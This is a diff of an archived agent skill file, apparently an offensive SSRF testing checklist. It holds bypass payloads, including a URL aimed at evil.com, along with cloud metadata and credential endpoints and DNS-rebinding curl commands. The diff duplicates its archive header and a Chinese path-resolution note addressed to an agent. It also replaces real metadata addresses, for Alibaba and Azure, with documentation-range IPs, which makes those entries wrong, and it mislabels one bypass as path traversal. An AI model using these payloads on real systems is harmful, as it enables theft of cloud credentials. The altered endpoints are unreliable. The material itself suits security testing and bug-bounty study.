@@ -1,9 +1,14 @@
 <!-- archived from /root/.hermes/skills/security/offensive-ssrf/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/offensive-ssrf/SKILL.md on 2026-10-21 -->
+
 ---
 name: offensive-ssrf
 description: "Server-Side Request Forgery testing checklist: SSRF discovery, blind SSRF with out-of-band, cloud metadata endpoints (AWS/GCP/Azure), SSRF filter bypass techniques (IP encoding, DNS rebinding, redirect chains), and SSRF to RCE escalation. Use for web app SSRF testing and bug bounty."
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-ssrf`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-ssrf/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/offensive-ssrf`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-ssrf/…')`，不要相对 `references/legacy/` 解析。
 
@@ -219,7 +224,7 @@ sequenceDiagram
   ```
 - **DNS Spoofing**: Register expired domains from allowlist
 - **Subdomain Takeover**: Control subdomains of allowed domains
-- **Path Traversal**: `https://<EMAIL-REDACTED>`
+- **Path Traversal**: `https://allowed-domain.com@evil.com`
 
 ### Denylist Bypasses
 
@@ -297,7 +302,7 @@ flowchart TD
 
 ### Additional Cloud Endpoints
 
-- **Alibaba Cloud**: `http://100.100.100.200/latest/meta-data/`
+- **Alibaba Cloud**: `http://198.51.100.200/latest/meta-data/`
 - **Packet Cloud**: `https://metadata.packet.net/userdata`
 - **ECS Task**: `http://169.254.170.2/v2/credentials/`
 - **OpenStack**: `http://169.254.169.254/openstack/latest/meta_data.json`
@@ -396,7 +401,7 @@ X-aws-ec2-metadata-token: <TOKEN_FROM_STEP1>
 4. SSRF through applications that intentionally support PUT (webhooks, API gateways)
 5. Vulnerable proxy servers that forward method override headers (`X-HTTP-Method-Override: PUT`)
 
-- **Azure**: `http://169.254.169.254/metadata/instance` (requires header `Metadata: true` and `api-version`; alternate IP `http://168.63.129.16/metadata/instance`)
+- **Azure**: `http://169.254.169.254/metadata/instance` (requires header `Metadata: true` and `api-version`; alternate IP `http://192.0.2.16/metadata/instance`)
 - **DigitalOcean**: `http://169.254.169.254/metadata/v1.json`
 - **Equinix Metal**: `http://169.254.169.254/metadata` (legacy `metadata.packet.net` now redirects here)
 - **Google Cloud**: `http://metadata.google.internal/computeMetadata/v1/`
@@ -626,7 +631,7 @@ Example usage:
 
 ```bash
 # Using rbndr.us: first resolves to your server, then to internal IP
-curl http://make-1.2.3.4-127.0.0.1-rbndr.us
+curl http://make-192.0.2.4-127.0.0.1-rbndr.us
 
 # Using 1u.ms
 curl http://1u.ms/A-127.0.0.1:1-2  # Alternates between external and localhost
